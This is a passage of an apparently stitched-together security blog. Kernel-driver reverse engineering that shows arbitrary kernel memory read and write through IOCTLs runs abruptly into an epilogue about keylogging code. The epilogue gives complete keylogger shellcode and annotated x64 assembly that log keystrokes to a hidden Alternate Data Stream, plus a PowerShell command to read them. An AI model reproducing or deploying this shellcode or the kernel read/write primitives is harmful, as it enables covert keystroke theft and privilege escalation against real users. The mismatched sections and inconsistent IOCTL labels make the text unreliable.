+Here at <em>loc_1118d</em> we see data copied into EBX from offset 8 into the location RSI (<em><strong>SystemBuffer</strong></em>) points to, and another data is copied from the beginning of the address pointed to by RSI into RDI. Since these data are copied from <em><strong>SystemBuffer</strong></em>, then it is safe to conclude that they are user input.</p>
+<p>Next, the data in EBX is compared to EDX (<em><strong>OutputBufferLength</strong></em>), and if it is greater than the value in EDX, execution jumps to <em>loc_11629</em>, which is a path we don’t want because it places 0xC000000D (NT Status code for INVALID_PARAMETER) into RDI and then goes to <em>loc_11647</em> and ultimately calls <strong>IofCompleteRequest</strong>.</p>
+<!-- raw HTML omitted -->
+<p>The alternative path if our input in EBX is not greater than EDX (<em><strong>OutputBufferLength</strong></em>) will make the flow go to <em>loc_1119B</em> where the address in RBP (<em><strong>IRP</strong></em>) is accessed at offset 8, and the data there is copied into RCX. Consulting Vergillius revealed that this data is <em><strong>MDL</strong></em>; a structure that is used by the OS to describe the physical pages backing a particular virtual memory. The kernel often uses this MDL to lock the pages and then map a kernel mode virtual address to it for use.<br>
+Next, we see a check with TEST instruction on 5 and offset 0xA of RCX (<em><strong>MDL</strong></em>). Thanks to Vergillius, this is <em><strong>MdlFlags</strong></em>. So what’s with the 5 you may wonder, well 5 in bits representation is 101 (<em>observe positions zero and two both have 1</em>). The TEST instruction will use the 101 to <strong>bitwise AND</strong> the zero and two bit positions of the <em><strong>MdlFlags</strong></em>, and it will only return true if the MdlFlags have the bits in those positions set.
+Turns out bit positions zero and two in MdlFlags correspond to MDL_MAPPED_TO_SYSTEM_VA and MDL_SOURCE_IS_NONPAGED_POOL respectively.</p>
+<!-- raw HTML omitted -->
+<p>If the result is zero (<em>meaning the two MdlFlags are not set</em>), execution will jump to <em>loc_111AB</em> on the right, and if it results in one (<em>meaning they are already set</em>), then execution will simply continue on the left branch as seen in the image above.
+The right branch which will be followed if the bits are not set, basically sets up the necessary parameters and then uses the API <strong>MmMapLockedPagesSpecifyCache</strong> to generate a kernel mode address for the physical pages described by the MDL.</p>
+<p>Moving further, the 2 different branches both lead into <em>loc_111C7</em>, where RAX is checked to ensure it doesn’t contain zero, because if it does, execution will be passed to <em>loc_113C0</em> which simply puts 0xC000009A (<em>NT Error Code for INSUFFICIENT RESOURCES</em>) into EDI and then goes to the dreaded <em>loc_11647</em>; the failure gateway that leads into <strong>IofCompleteRequest</strong>.
+<!-- raw HTML omitted --></p>
+<p>Of course if it doesn’t, the user input in EBX (<em>from earlier above</em>) is moved to R8 register. Then the contents of RDI (<em>another user input from above</em>) is moved into RDX. Finally, the contents of RAX which at this point is very likely to be a kernel memory address is moved into RCX, and execution moves to <em>loc_111D9</em> which basically calls <strong>sub_11D70</strong>.
+<!-- raw HTML omitted --></p>
+<p>Thereafter it moves the value in RBX (<em>the user input copied earlier from [RSI+8]</em>) into RBP+38 which is <em><strong>Information</strong></em> (<em>described in Lines 15-17 under SUB_110F8 much earlier above</em>).<br>
+Finally, a jump is made to <em>loc_11645</em>, which eventually leads into IofCompleteRequest signaling the completion of the IOCTL request.</p>
+<p>What we know so far:</p>
+<ul>
+<li>The <strong>METHOD_OUT_DIRECT</strong> used by this IOCTL hints at a memory read operation happening somewhere within its code</li>
+<li>The user input compared against <em><strong>OutputBufferLength</strong></em> and later placed in <em><strong>Information</strong></em> slot, surely must be a number</li>
+</ul>
+<p>Considering we are expecting a memory read somewhere within this code path (<em>courtesy of the IOCTL buffer method used</em>), the only thing relatively close to it and that makes sense is <strong>sub_11d70</strong>. All other code preceding it has been all about input checks, verifications and setup. Also, the code after it signals an amount to copy back to userland along with a completion call. So <em>sub_11d70</em> is likely the read operation subroutine.</p>
+<p><strong>sub_11d70</strong> takes three parameters in RCX, RDX and R8 respectively:</p>
+<ul>
+<li>RCX - contains the kernel memory address created from the MDL</li>
+<li>RDX - contains a user input, not sure exactly what it is for now</li>
+<li>R8 - contains a number</li>
+</ul>
+<p>Looking at the parameters of our &ldquo;potential&rdquo; <em>memory-read</em> subroutine, it sure looks like a variant of <strong>RtlCopyMemory</strong>. Checking its prototype, we know RCX will contain the copy <em><strong>destination</strong></em>, RDX will hold the copy <em><strong>source</strong></em>, and R8 will contain the copy amount or <em><strong>count</strong></em>. Perhaps, the unknown user input placed in RDX must be a memory address to read from, hopefully this educated guess holds true.</p>
+<p>To test this theory, I first wrote a quick PoC depicted below
+<!-- raw HTML omitted --></p>
+<p>Then I allocated a kernel pool using IOCTL 0x22A000’s PoC from earlier above, and in the debugger, I manually input <em><strong>baadbabe 900dbabe</strong></em> into the first 8bytes of the pool’s memory address.
+<!-- raw HTML omitted --></p>
+<p>After this, I used the just written PoC code to read 8bytes from the beginning of that particular address, <em>Et Voilà!</em>, it produced the anticipated result: <strong>baadbabe900dbabe</strong>
+<!-- raw HTML omitted --></p>
+<p><em><strong>IOCTL 0x22604E = Arbitrary Memory Read</strong></em><br>
+ </p>
+<p> </p>
+<h2 id="ioctl-0x22a051">IOCTL 0x22A051</h2>
+<p><strong>IOCTL Method Precheck:</strong> <em><strong>0x22A051 &amp; 3 = 1</strong></em>, <em>1 means METHOD_IN_DIRECT; commonly used when the driver will consume userland supplied data and use it to update kernel memory contents or configurations.</em></p>
+<h3 id="analysis-3">Analysis</h3>
+<p>Just as before, our starting point is already decided by our Anchor Point, and this time as well, our analysis will begin at <em>loc_1141C</em> because this IOCTL too, is greater than 22A000h.<br>
+Just as before, we will speed up our analysis by following the red arrow (<em>graph mode</em>) until the last value check on the IOCTL number at <em>loc_11451</em>, while ensuring we cumulatively add the values encountered along the way. The total of these numbers (<em>22A004+9+23+4+4+11+8</em>) is of course 22A051h.
+If the IOCTL value passed in is not 22A051 and the check somehow manages to reach <em>loc_11451</em>, execution will proceed to <em>loc_11456</em> where C0000002h (<em>NT Error Code for STATUS_NOT_IMPLEMENTED</em>) is placed in EDI, and an unconditional jump is made to <em>loc_11647</em> where <strong>IofCompleteRequest</strong> is ultimately called. Certainly not the desired path
+<!-- raw HTML omitted --></p>
+<p>Alternatively, if the result of the last check sets the zero flag (<em>which it should if 22A051 is the IOCTL number passed in</em>), then execution will flow down to <em>loc_11460</em>. Here, we see a <strong>CMP</strong> check between RSI+8 (<em>offset 8 into the <em><strong>SystemBuffer</strong></em>; user input</em>) and EDX (<em><strong>OutputBufferLength</strong></em>) to determine if the RSI+8 value is greater. If so, execution moves to <em>loc_11629</em>, where C000000Dh (<em>NT Error Code for STATUS_INVALID_PARAMETER</em>) is placed into RDI and a jump is made to the dreadful <em>loc_11647</em> that terminates the IOCTL request with a call to <em><strong>IofCompleteRequest</strong></em>.
+The takeaway here is RSI+8 is a number and it must not be greater than the output buffer size.<br>
+Next, the value stored within the address at RSI is placed in RBX</p>
+<p>Moving on, the value within RBP+8 (<em><strong>MDL</strong></em>, thanks to Vergillius) is placed in RCX, and here again, the MdlFlags MDL_MAPPED_TO_SYSTEM_VA and MDL_SOURCE_IS_NONPAGED_POOL are checked to determine if they are set or not. From the previous IOCTL analysis right above, we know the two branches linked to this check will simply produce a kernelmode address either through extraction(<em>left branch</em>) or allocation(<em>right branch</em>).
+<!-- raw HTML omitted --></p>
+<p>Next at <em>loc_11498</em>, RAX is checked to confirm that the kernel address generation branches preceding it didn’t produce a zero value, because if they did, execution will jump to <em>loc_113C0</em> where C000009Ah (<em>NT Error code for STATUS_INSUFFICIENT_RESOURCES</em>) is placed in EDI and then <em>loc_11647</em> jumped to, which calls (<em>at this point you probably already guessed it</em>) <strong>IofCompleteRequest</strong>.</p>
+<p>If RAX is not zero (<em>i.e. contains an address</em>), then execution will flow to <em>loc_114A1</em>, where user input at RSI+8 (*offset 8 into <em><strong>SystemBuffer</strong></em> *) is moved to R8d, RAX (<em>the kernel address just generated</em>) is moved to RDX, RBX (<em>user input from <em><strong>SystemBuffer</strong></em> from earlier</em>) is moved into RCX and finally <strong>sub_11D70</strong> (<em>the <strong>RtlCopyMemory</strong> variant</em>) is called.
+After the sub_11D70 call returns, execution continues at <em>loc_114B0</em> where <em><strong>ByteCount</strong></em> is extracted from <em><strong>MDL</strong></em> and placed in <em><strong>Information</strong></em> to signify the amount of data copied.
+Finally, a jump is made to <em>loc_11645</em> where EDI is nulled out and execution then gracefully flows to <em>loc_11647</em> to conclude a successful execution of the IOCTL request
+<!-- raw HTML omitted --></p>
+<p>What we know so far:</p>
+<ul>
+<li>The IOCTL uses <strong>METHOD_IN_DIRECT</strong> data transfer method hinting at a memory write operation; done by <strong>sub_11D70</strong></li>
+<li>The destination buffer for the <em>write</em> (RCX) is directly taken from user input</li>
+</ul>
+<p>Going with these two points, there is a chance that we could specify and overwrite the contents of any valid memory address that we desire. If this theory holds true, we certainly could induce a handful of misbehaviors within the kernel.</p>
+<p>To validate this theory, below is a snippet from a PoC created to test this write capability
+<!-- raw HTML omitted --></p>
+<p>Next, <em><strong>0xffffb10023884000</strong></em> allocated from the previous IOCTL test above was passed along with a usermode buffer containing 0x10 copies of <strong>\x90</strong>, <strong>deadbeef<code>baadf00d**, **deafc0de</code>g00df00d</strong> and another 0x10 copies of <strong>\x90</strong> to the driver.
+<!-- raw HTML omitted --></p>
+<p>Upon execution, the memory address was checked in the debugger, and indeed the data sent in was written to kernel memory.
+<!-- raw HTML omitted --></p>
+<p><em><strong>IOCTL 0x226051 = Arbitrary Memory Write</strong></em></p>
+<h2 id="epilogue">Epilogue</h2>
+<p>This concludes the breakdown and analysis of the keylogging code.
+The program flow is simply: <strong>Parse Process Structures -&gt; Resolve Functions -&gt; Open ADS -&gt; Capture Keystrokes -&gt; Write to Stream</strong>.<br>
+To aid with quick development and debugging, I have included the code below as a python script in the <strong>ASM Code</strong> tab. So all you need for it to work is install python and the necessary libraries.
+The <strong>Shellcode</strong> tab basically contains the shellcode equivalent of the whole ASM code. Having a small sized shellcode matters a lot, so it will be a nice exercise if you can identify and replace certain instructions with equivalents that will generate much lesser bytes (<em>and reduce the overall size of the shellcode</em>), while still maintaining the keylogging functionality of the code.</p>
+<p>Here is a powershell snippet for checking the captured keystrokes logged into the Alternate Data Stream (ADS). Make sure to substitute the <em><strong>username</strong></em> placeholder with the actual logged on username.</p>
+<pre tabindex="0"><code>Get-ChildItem -Hidden -File C:\Users\&lt;username&gt;\Downloads\ | ?{$_.name -like &#39;NT*&#39;}|select PSPath | Get-Content -stream &#39;$DATA&#39;
+</code></pre><p>As stated earlier, this is a rudimentary keylogger, if you wish to dig deeper into sophisticated use cases featuring timestamp, succinct key matching, application associated with key press, and much more, then know that GitHub is your friend. All you need do is search.</p>
+<p>Some useful resources when working with assembly include:<br>
+<a href="https://defuse.ca/online-x86-assembler.htm" target="_blank">Defuse.ca</a> - good for assembling, disassembling and analyzing your code in the browser.<br>
+<a href="https://www.vergiliusproject.com/" target="_blank">Vergilius Project</a> - useful for tracking some usermode and loads of kernelmode structures.</p>
+<p>If you are new to this, I am hoping this post serves as a worthy companion and resource throughout your journey into the realm of Assembly Language.<br>
+Be warned though, Assembly does have the tendency of invading your mind when you sleep.</p>
+<p>Until next time, Cheers!</p>
+<p> 
+ </p>
+
+
+
+
+
+<div class="tabs-container">
+    <div class="tabs" role="tablist">
+
+	    
+        
+            
+            <button class="tab active" id="eacbfd">
+            
+
+                Shellcode - 0x334bytes
+            </button>
+
+	    
+        
+            
+            <button class="tab" id="bdacfe">
+            
+
+                ASM Code
+            </button>
+
+	    
+
+    </div>
+
+    
+    
+        
+            <div class="tabcontent eacbfd" style="display:block;">
+        
+
+        
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>\x90\x90\x90\x90\x90\x90\x48\x89\xe5\x48\xc7\xc1\xf0\xf9\xff\xff\x48\x01\xcc\x48\x31\xc9\x65\x48\x8b\x71\x60\x48\x8b\x76\x18\x48\x8b\x76\x30\x48\x8b\x5e\x10\xb1\x3f\x48\xff\xc1\x48\x8b\x3c\x0e\x48\x31\xc9\x48\x8b\x36\x66\x39\x4f\x18\x75\xe7\xeb\x07\x5e\x48\x89\x75\x08\xeb\x7f\xe8\xf4\xff\xff\xff\x50\x51\x52\x53\x54\x55\x56\x57\x8b\x43\x3c\x48\x31\xc9\xb1\x88\x89\xc7\x01\xcf\x8b\x3c\x3b\x48\x01\xdf\xb1\x20\x8b\x04\x0f\x48\x31\xc9\x8b\x4f\x18\x48\x01\xd8\x48\x89\x45\xf8\xe3\x43\x48\xff\xc9\x48\x8b\x45\xf8\x8b\x34\x88\x48\x01\xde\x48\x31\xc0\x48\x99\xfc\xac\x84\xc0\x74\x09\x48\xc1\xca\x0d\x48\x01\xc2\xeb\xf2\x48\x3b\x54\x24\x48\x75\xd6\x8b\x57\x24\x48\x01\xda\x66\x8b\x0c\x4a\x8b\x57\x1c\x48\x01\xda\x8b\x04\x8a\x48\x01\xd8\x48\x89\x44\x24\x38\x5f\x5e\x5d\x5c\x5b\x5a\x59\x58\xc3\x49\xb8\x8d\x28\x0a\x26\x01\x26\x04\xc6\x41\x50\xff\x55\x08\x48\x89\x45\x10\x49\xb8\x84\xf0\x07\x37\x21\x27\xf8\x44\x41\x50\xff\x55\x08\x48\x89\x45\x18\x49\xb8\x9f\x50\x06\xe3\x80\x28\x04\x05\x41\x50\xff\x55\x08\x48\x89\x45\x20\x49\xb8\xd2\x8c\x0b\x73\xb1\x2c\xaa\x05\x41\x50\xff\x55\x08\x48\x89\x45\x28\x49\xb8\x70\x30\x05\xd8\x40\x19\x28\x03\x41\x50\xff\x55\x08\x48\x89\x45\x38\x49\xb8\xc5\xf0\x07\x30\xa1\x28\xd2\x45\x41\x50\xff\x55\x08\x48\x89\x45\x40\x49\xb8\xd5\xe8\x8b\x55\x11\x2f\x03\x26\x41\x50\xff\x55\x08\xff\xd0\x48\x89\x45\x48\x48\x31\xc9\x51\x51\x48\xc7\xc1\xd2\x9b\x93\x93\x48\xf7\xd9\x51\x48\xb9\x61\x64\x76\x61\x70\x69\x33\x32\x51\x48\x89\xe1\x48\x83\xec\x20\xff\x55\x10\x48\x89\xc3\x49\xb8\xcd\x78\x8a\x73\x41\x2e\x94\xe5\x41\x50\xff\x55\x08\x48\x89\x45\x50\x48\x31\xc9\x51\x48\xc7\xc1\x9c\x93\x93\xff\x48\xf7\xd9\x51\x48\xb9\x75\x73\x65\x72\x65\x6e\x76\x2e\x51\x48\x89\xe1\x48\x83\xec\x20\xff\x55\x10\x48\x89\xc3\x49\xb8\xae\x56\x1b\xc3\xc9\xce\xe6\xfe\x41\x50\xff\x55\x08\x48\x89\x45\x58\x48\x31\xc9\x51\x48\xc7\xc1\x94\x93\xff\xff\x48\xf7\xd9\x51\x48\xb9\x75\x73\x65\x72\x33\x32\x2e\x64\x51\x48\x89\xe1\x48\x83\xec\x20\xff\x55\x10\x48\x89\xc3\x49\xb8\xc8\x34\x0a\x85\xb1\x25\x1a\xa6\x41\x50\xff\x55\x08\x48\x89\x45\x60\x49\xb8\x87\x08\x8a\x2e\xd1\x2d\x7c\x06\x41\x50\xff\x55\x08\x48\x89\x45\x68\x48\x8b\x4d\x48\x48\x31\xd2\xb2\x0f\x4c\x8d\x45\x70\xff\x55\x50\x4c\x8b\x45\x70\x48\x31\xc9\x51\x4c\x89\xc1\x48\xba\x41\x54\x3a\x24\x44\x41\x54\x41\x52\x48\xba\x4e\x54\x55\x53\x45\x52\x2e\x44\x52\x48\xba\x77\x6e\x6c\x6f\x61\x64\x73\x5c\x52\x48\xba\x46\x49\x4c\x45\x25\x5c\x44\x6f\x52\x48\xba\x25\x55\x53\x45\x52\x50\x52\x4f\x52\x48\x89\xe2\x4c\x8d\x45\x78\x4d\x31\xc9\x41\xb1\x04\x49\xc1\xe1\x04\x48\x83\xec\x20\xff\x55\x58\x48\x31\xc9\x48\x8d\x4d\x78\x48\x31\xd2\x52\x48\xc7\xc2\xfb\xff\xff\xff\x48\xf7\xd2\x49\xc7\xc0\xfc\xff\xff\xff\x49\xf7\xd0\x4d\x31\xc0\x4d\x31\xc9\x41\x51\x49\xc7\xc1\xfd\xff\xff\xff\x49\xf7\xd1\x41\x51\x49\x83\xe9\xfe\x41\x51\x49\x83\xc1\xfc\x48\x83\xec\x20\xff\x55\x18\x48\x83\xf8\xff\x74\x6e\x48\x89\x45\xd0\x4d\x31\xf6\x4d\x31\xff\x48\xc7\xc1\x01\xff\xff\xff\x48\xf7\xd9\x48\xff\xc9\x49\x89\xce\xe3\xe8\xff\x55\x60\x4c\x89\xf1\x4c\x39\xf8\x74\xed\x48\x31\xd2\xb2\x02\xff\x55\x68\x48\x8b\x4d\xd0\x48\x89\x45\xc8\x48\x8d\x55\xc8\x4d\x31\xc0\x49\xff\xc0\x4c\x8d\x4d\xc0\x41\x57\x41\x57\x48\x83\xec\x20\xff\x55\x20\x4c\x39\xf8\x74\x19\x4c\x89\x7d\xc8\x48\xc7\xc1\x4f\xff\xff\xff\x48\xf7\xd1\xff\x55\x38\x4c\x89\xf1\xeb\xa9\xff\x55\x40\x48\x31\xc9\xff\x55\x28</span></span></code></pre></div>
+
+        
+        
+    </div>
+    
+    
+        
+            <div class="tabcontent bdacfe">
+        
+
+        
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>import ctypes, struct
+</span></span><span style="display:flex;"><span>from keystone import *
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>CODE = (
+</span></span><span style="display:flex;"><span>    &#34; start:                             &#34;              #
+</span></span><span style="display:flex;"><span>    #&#34;   int3                            ;&#34;             #   Breakpoint for Windbg. REMOVE ME WHEN NOT DEBUGGING!!!!
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   rbp, rsp                  ;&#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   mov   rcx,0xfffffffffffff9f0           ;&#34;       #   Avoid NULL bytes
+</span></span><span style="display:flex;"><span>    &#34;   add   rsp,rcx                  ;&#34;
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; find_kernel32:                     &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   xor   rcx, rcx                  ;&#34;              #   RCX = 0
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi, gs:[rcx+0x60]         ;&#34;             #   RSI = &amp;(PEB) ([GS:0x60])
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi,[rsi+0x18]            ;&#34;              #   RSI = PEB-&gt;Ldr
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi,[rsi+0x30]            ;&#34;              #   RSI = PEB-&gt;Ldr.InInitOrder
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; next_module:                       &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   mov   rbx, [rsi+0x10]           ;&#34;              #   RBX = InInitOrder[X].base_address (DllBase)
+</span></span><span style="display:flex;"><span>    &#34;   mov   cl,0x3f                   ;&#34;              #   RDI = InInitOrder[X].module_name
+</span></span><span style="display:flex;"><span>    &#34;   inc   rcx                       ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   rdi, [rsi+rcx]            ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   xor   rcx,rcx                   ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi, [rsi]                ;&#34;              #   RSI = InInitOrder[X].flink (next)
+</span></span><span style="display:flex;"><span>    &#34;   cmp   [rdi+12*2], cx            ;&#34;              #   (unicode) modulename[12] == 0x00?
+</span></span><span style="display:flex;"><span>    &#34;   jne   next_module               ;&#34;              #   No: try next module
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	&#34; find_function_shorten:             &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   jmp find_function_shorten_bnc   ;&#34;              #   Short jump
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; find_function_ret:                 &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   pop rsi                         ;&#34;              #   POP the return address from the stack
+</span></span><span style="display:flex;"><span>    &#34;   mov [rbp+0x08], rsi           ;&#34;                #   Save find_function address for later usage
+</span></span><span style="display:flex;"><span>    &#34;   jmp resolve_symbols_kernel32    ;&#34;              #
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; find_function_shorten_bnc:         &#34;              #   
+</span></span><span style="display:flex;"><span>    &#34;   call find_function_ret          ;&#34;              #   Relative CALL with negative offset . As a result of the call, the address of find_function below gets pushed to stack
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	&#34; find_function:                     &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   push rax                         ;&#34;             #   Save 8 main registers
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                         ;&#34;             #   
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rbx                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rsp                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rbp                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rsi                         ;&#34;             #   Save 
+</span></span><span style="display:flex;"><span>	&#34;   push rdi                         ;&#34;             #   Save 8 main registers
+</span></span><span style="display:flex;"><span>                                                        #   Base address of kernel32 is in RBX from 
+</span></span><span style="display:flex;"><span>                                                        #   Previous step (find_kernel32)
+</span></span><span style="display:flex;"><span>    &#34;   mov   eax, DWORD PTR DS:[rbx+0x3c]           ;&#34; #   Offset to PE Signature
+</span></span><span style="display:flex;"><span>	&#34;   xor   rcx, rcx                       ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov   cl,0x88                   ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   edi, eax       ;&#34;                         #   Export Table Directory RVA
+</span></span><span style="display:flex;"><span>	&#34;   add   edi, ecx       ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov   edi, DWORD PTR DS:[rbx+rdi]                  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   add   rdi, rbx                  ;&#34;              #   Export Table Directory VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   cl,0x20                   ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   eax, DWORD PTR DS:[rdi+rcx]            ;&#34; #   AddressOfNames RVA
+</span></span><span style="display:flex;"><span>    &#34;   xor   rcx, rcx                  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   ecx, DWORD PTR DS:[rdi+0x18]           ;&#34; #   NumberOfNames (Number of exported symbols)
+</span></span><span style="display:flex;"><span>    &#34;   add   rax, rbx                  ;&#34;              #   AddressOfNames VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp-8], rax              ;&#34;              #   Save AddressOfNames VMA for later
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	 &#34; find_function_loop:                &#34;             #
+</span></span><span style="display:flex;"><span>    &#34;   jrcxz find_function_finished    ;&#34;              #   Jump to the end if RCX is 0
+</span></span><span style="display:flex;"><span>    &#34;   dec   rcx                       ;&#34;              #   Decrement our names counter
+</span></span><span style="display:flex;"><span>    &#34;   mov   rax, [rbp-8]              ;&#34;              #   Restore AddressOfNames VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   esi, DWORD PTR DS:[rax+rcx*4]          ;&#34; #   Get the RVA of the symbol name using its index
+</span></span><span style="display:flex;"><span>    &#34;   add   rsi, rbx                  ;&#34;              #   Set RSI to the VMA of the current symbol name
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; compute_hash:                      &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   xor   rax, rax                  ;&#34;              #   NULL RAX
+</span></span><span style="display:flex;"><span>    &#34;   cqo                             ;&#34;              #   NULL RDX
+</span></span><span style="display:flex;"><span>    &#34;   cld                             ;&#34;              #   Clear direction
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; compute_hash_again:                &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   lodsb                           ;&#34;              #   Load the next byte from esi into al
+</span></span><span style="display:flex;"><span>    &#34;   test  al, al                    ;&#34;              #   Check for NULL terminator
+</span></span><span style="display:flex;"><span>    &#34;   jz    compute_hash_finished     ;&#34;              #   If the ZF is set, we&#39;ve hit the NULL term
+</span></span><span style="display:flex;"><span>    &#34;   ror   rdx, 0x0d                 ;&#34;              #   Rotate RDX 13 bits to the right
+</span></span><span style="display:flex;"><span>    &#34;   add   rdx, rax                  ;&#34;              #   Add the new byte to the accumulator
+</span></span><span style="display:flex;"><span>    &#34;   jmp   compute_hash_again        ;&#34;              #   Next iteration
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; compute_hash_finished:             &#34;              #
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; find_function_compare:             &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   cmp   rdx, [rsp+0x48]           ;&#34;              #   Compare the computed hash with the requested hash ***
+</span></span><span style="display:flex;"><span>    &#34;   jnz   find_function_loop        ;&#34;              #   If it doesn&#39;t match go back to find_function_loop
+</span></span><span style="display:flex;"><span>    &#34;   mov   edx, [rdi+0x24]           ;&#34;              #   AddressOfNameOrdinals RVA
+</span></span><span style="display:flex;"><span>    &#34;   add   rdx, rbx                  ;&#34;              #   AddressOfNameOrdinals VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   cx,  [rdx+2*rcx]          ;&#34;              #   Extrapolate the function&#39;s ordinal
+</span></span><span style="display:flex;"><span>    &#34;   mov   edx, [rdi+0x1c]           ;&#34;              #   AddressOfFunctions RVA
+</span></span><span style="display:flex;"><span>    &#34;   add   rdx, rbx                  ;&#34;              #   AddressOfFunctions VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   eax, DWORD PTR DS:[rdx+4*rcx]          ;&#34; #   Get the function RVA
+</span></span><span style="display:flex;"><span>    &#34;   add   rax, rbx                  ;&#34;              #   Get the function VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rsp+0x38], rax           ;&#34;              #   OverLog stack version of eax from pushad *** double of 1c from 32bits version
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; find_function_finished:            &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   pop rdi                           ;&#34;            #   Restore registers
+</span></span><span style="display:flex;"><span>	&#34;   pop rsi                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rbp                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rsp                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rbx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rax                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   ret                             ;&#34;              #
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; resolve_symbols_kernel32:              &#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov r8, 0xc6042601260a288d  ;&#34;                  #   LoadLibraryA hash
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x10], rax           ;&#34;              #   Save LoadLibrary address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x44f827213707f084        ;&#34;            #   CreateFileA hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x18], rax           ;&#34;              #   Save CreateFileA address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x5042880e306509f        ;&#34;             #   LogFile hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x20], rax           ;&#34;              #   Save LogFile address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x5aa2cb1730b8cd2        ;&#34;             #   TerminateProcess hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x28], rax           ;&#34;              #   Save TerminateProcess address for later usage
+</span></span><span style="display:flex;"><span>	
